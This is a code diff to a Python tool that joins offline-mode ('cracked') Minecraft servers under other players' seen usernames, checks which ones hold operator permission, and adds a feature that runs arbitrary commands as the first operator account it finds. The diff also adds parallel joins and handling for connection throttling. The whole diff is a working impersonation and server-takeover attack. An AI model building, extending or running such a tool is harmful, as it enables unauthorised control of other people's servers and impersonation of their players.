@@ -18,6 +18,7 @@ import struct
 import json
 import re
 import os
+import queue
 import random
 import sys
 import time
@@ -6494,6 +6495,37 @@ def _op_recv(sock, compression_threshold):
     return packet_id, buf, pos
 
 
+def _op_normalize_commands(commands):
+    out = []
+    for raw in commands or []:
+        if raw is None:
+            continue
+        for line in str(raw).splitlines():
+            command = line.strip()
+            if command.startswith("/"):
+                command = command[1:].strip()
+            if command:
+                out.append(command[:1024])
+    return out
+
+
+def _op_run_commands(sock, compression_threshold, commands):
+    sent = 0
+    error = ""
+    for command in commands:
+        try:
+            body = varint_encode(7) + write_string(command)
+            _op_send(sock, body, compression_threshold)
+            sent += 1
+            time.sleep(0.15)
+        except Exception as exc:
+            error = display_text(str(exc) or "send failed", 160)
+            break
+    if sent:
+        time.sleep(0.2)
+    return sent, error
+
+
 def _op_client_information_body():
     body = bytearray()
     body += varint_encode(0)                 # configuration Client Information id
@@ -6509,11 +6541,15 @@ def _op_client_information_body():
     return bytes(body)
 
 
-def _op_probe(host, port, username, protocol, proxy=None):
+def _op_probe(host, port, username, protocol, proxy=None, commands=None,
+              claim_commands=None, cancel_event=None):
     """Log in as one offline username and check the gamemode-switcher permission.
 
     Returns a dict with ``outcome`` in ``op``/``no_op``/``throttled``/
-    ``disconnect``/``online``/``error`` and a human-readable ``message``.
+    ``disconnect``/``online``/``error``/``cancelled`` and a human-readable
+    ``message``.  If ``commands`` are supplied they run only on the first
+    op account (coordinated by ``claim_commands``).  When ``cancel_event`` is
+    set after an op is found, other in-flight probes exit early.
     """
     ids = _op_finder_ids(protocol)
     if ids is None:
@@ -6521,6 +6557,9 @@ def _op_probe(host, port, username, protocol, proxy=None):
                 "message": f"Unsupported protocol {protocol}"}
     if not USERNAME_PATTERN.match(username or ""):
         return {"outcome": "error", "message": "Invalid username"}
+    if cancel_event is not None and cancel_event.is_set():
+        return {"outcome": "cancelled",
+                "message": "Stopped after finding an OP account"}
 
     sock = None
     compression_threshold = -1
@@ -6546,6 +6585,9 @@ def _op_probe(host, port, username, protocol, proxy=None):
         player_id = None
         packets = 0
         while True:
+            if cancel_event is not None and cancel_event.is_set():
+                return {"outcome": "cancelled",
+                        "message": "Stopped after finding an OP account"}
             now = time.monotonic()
             if now > deadline:
                 if state == "play" and player_id is not None:
@@ -6709,12 +6751,31 @@ def _op_probe(host, port, username, protocol, proxy=None):
                     if 24 <= event_id <= 28:
                         level = event_id - 24
                         if level >= 2:
+                            first_op = True
+                            message = (
+                                f"Gamemode switcher allowed "
+                                f"(permission level {level})")
+                            if commands:
+                                if (claim_commands is None
+                                        or claim_commands()):
+                                    if cancel_event is not None:
+                                        cancel_event.set()
+                                    sent, error = _op_run_commands(
+                                        sock, compression_threshold,
+                                        commands)
+                                    message += f"; ran {sent} command(s)"
+                                    if error:
+                                        message += f"; command error: {error}"
+                                else:
+                                    first_op = False
+                                    message += "; commands already run"
+                            elif cancel_event is not None:
+                                cancel_event.set()
                             return {
                                 "outcome": "op",
-                                "message": (
-                                    f"Gamemode switcher allowed "
-                                    f"(permission level {level})"),
+                                "message": message,
                                 "permission_level": level,
+                                "first_op": first_op,
                             }
                         return {
                             "outcome": "no_op",
@@ -6744,7 +6805,7 @@ def _op_probe(host, port, username, protocol, proxy=None):
 
 
 def find_ops(host, port, names, on_status=None, on_result=None,
-             stop_event=None):
+             stop_event=None, stop_on_op=True, commands=None):
     """Try every seen name on a cracked server and report op permission.
 
     The first connection runs alone.  The second joins after a short pause so
@@ -6753,6 +6814,11 @@ def find_ops(host, port, names, on_status=None, on_result=None,
     15 s if still throttled, then giving up on a third throttle.  On servers
     with no throttle, the remaining names join in parallel in batches sized
     to the server's free player slots.
+
+    ``stop_on_op`` defaults to True: once an op account is found, remaining
+    checks are abandoned.  Set it to False to test every name anyway.
+    ``commands`` are chat commands run on the first op account found, whether
+    or not checking stops there.
     """
     def status(message):
         if on_status:
@@ -6778,6 +6844,18 @@ def find_ops(host, port, names, on_status=None, on_result=None,
             time.sleep(delay)
 
     results = {}
+    norm_commands = _op_normalize_commands(commands)
+    cancel_event = threading.Event() if stop_on_op else None
+    command_lock = threading.Lock()
+    commands_claimed = False
+
+    def claim_commands():
+        nonlocal commands_claimed
+        with command_lock:
+            if commands_claimed:
+                return False
+            commands_claimed = True
+            return True
 
     def finish(ok, error=""):
         return {"ok": bool(ok), "error": error,
@@ -6834,10 +6912,17 @@ def find_ops(host, port, names, on_status=None, on_result=None,
         total = len(valid_names)
         status(f"Testing {total} name(s) on {host}:{port}")
 
+        def probe(name):
+            return _op_probe(
+                host, port, name, protocol,
+                commands=norm_commands,
+                claim_commands=claim_commands,
+                cancel_event=cancel_event)
+
         # First join must succeed; a disconnect here means the server is
         # refusing us (whitelist, ban, throttle, online-mode, etc.).
         first = valid_names[0]
-        first_res = _op_probe(host, port, first, protocol)
+        first_res = probe(first)
         outcome = first_res["outcome"]
         first_reason = first_res.get("message", "")
         first_whitelisted = (
@@ -6853,6 +6938,8 @@ def find_ops(host, port, names, on_status=None, on_result=None,
             return finish(False, reason)
         if first_whitelisted:
             status(f"{first}: {first_reason or 'whitelisted'}")
+        if outcome == "op" and stop_on_op:
+            return finish(True)
 
         if total == 1:
             return finish(True)
@@ -6873,7 +6960,7 @@ def find_ops(host, port, names, on_status=None, on_result=None,
                         status(
                             f"Waiting {throttle_delay:g}s between joins")
                         sleep(wait)
-                attempt = _op_probe(host, port, name, protocol)
+                attempt = probe(name)
                 last_attempt_end = time.monotonic()
                 out = attempt["outcome"]
                 if out == "throttled":
@@ -6899,6 +6986,8 @@ def find_ops(host, port, names, on_status=None, on_result=None,
         second_out = second_res["outcome"]
         results[second] = second_out
         result(second, second_out, second_res.get("message", ""))
+        if second_out == "op" and stop_on_op:
+            return finish(True)
         if second_out == "online":
             return finish(
                 False, "Server requires Mojang authentication "
@@ -6924,6 +7013,8 @@ def find_ops(host, port, names, on_status=None, on_result=None,
                 out = attempt["outcome"]
                 results[name] = out
                 result(name, out, attempt.get("message", ""))
+                if out == "op" and stop_on_op:
+                    return finish(True)
                 if out == "online":
                     return finish(
                         False,
@@ -6939,51 +7030,66 @@ def find_ops(host, port, names, on_status=None, on_result=None,
             if not batch:
                 break
             status(f"Joining {len(batch)} name(s) in parallel")
-            with ThreadPoolExecutor(
-                    max_workers=max(1, len(batch))) as pool:
-                futures = {
-                    pool.submit(
-                        _op_probe, host, port, name, protocol): name
-                    for name in batch
-                }
-                throttled = []
-                aborted = None
-                for future, name in futures.items():
-                    try:
-                        attempt = future.result()
-                    except Exception as exc:
-                        attempt = {
-                            "outcome": "error",
-                            "message": display_text(str(exc), 300),
-                        }
-                    out = attempt["outcome"]
-                    if out == "throttled":
-                        throttled.append(name)
-                        continue
-                    results[name] = out
-                    result(name, out, attempt.get("message", ""))
-                    if out == "online":
-                        aborted = (
-                            "Server requires Mojang authentication "
-                            "(not a cracked server)")
-                    elif out in ("disconnect", "error"):
-                        status(f"{name}: {attempt.get('message') or out}")
-                last_attempt_end = time.monotonic()
-                if aborted:
-                    return finish(False, aborted)
-                if throttled:
-                    throttle_stage = 1
-                    throttle_delay = OP_FINDER_THROTTLE_DELAYS[0]
-                    status(
-                        "Server throttled connections; switching to "
-                        f"{throttle_delay:g}s between joins")
-                    retry_queue.extend(throttled)
-                    # Keep retry order deterministic.
-                    retry_queue.extend(remaining[index:])
-                    index = len(remaining)
-                    sleep(OP_FINDER_SETTLE_DELAY)
+            done_queue = queue.Queue()
+
+            def worker(batch_name):
+                try:
+                    attempt = probe(batch_name)
+                except Exception as exc:
+                    attempt = {
+                        "outcome": "error",
+                        "message": display_text(str(exc), 300),
+                    }
+                done_queue.put((batch_name, attempt))
+
+            for batch_name in batch:
+                threading.Thread(
+                    target=worker, args=(batch_name,), daemon=True).start()
+
+            throttled = []
+            aborted = None
+            for _ in range(len(batch)):
+                name, attempt = done_queue.get()
+                out = attempt["outcome"]
+                if out == "cancelled":
                     continue
+                if out == "throttled":
+                    throttled.append(name)
+                    continue
+                if (out == "op" and stop_on_op and norm_commands
+                        and not attempt.get("first_op", False)):
+                    # Another op found the account that is running the
+                    # configured commands; wait for that probe to finish so
+                    # its command list is not cut off by process exit.
+                    continue
+                results[name] = out
+                result(name, out, attempt.get("message", ""))
+                if out == "op" and stop_on_op:
+                    if cancel_event is not None:
+                        cancel_event.set()
+                    return finish(True)
+                if out == "online":
+                    aborted = (
+                        "Server requires Mojang authentication "
+                        "(not a cracked server)")
+                elif out in ("disconnect", "error"):
+                    status(f"{name}: {attempt.get('message') or out}")
+            last_attempt_end = time.monotonic()
+            if aborted:
+                return finish(False, aborted)
+            if throttled:
+                throttle_stage = 1
+                throttle_delay = OP_FINDER_THROTTLE_DELAYS[0]
+                status(
+                    "Server throttled connections; switching to "
+                    f"{throttle_delay:g}s between joins")
+                retry_queue.extend(throttled)
+                # Keep retry order deterministic.
+                retry_queue.extend(remaining[index:])
+                index = len(remaining)
                 sleep(OP_FINDER_SETTLE_DELAY)
+                continue
+            sleep(OP_FINDER_SETTLE_DELAY)
         return finish(True)
     except InterruptedError:
         return finish(False, "Stopped")
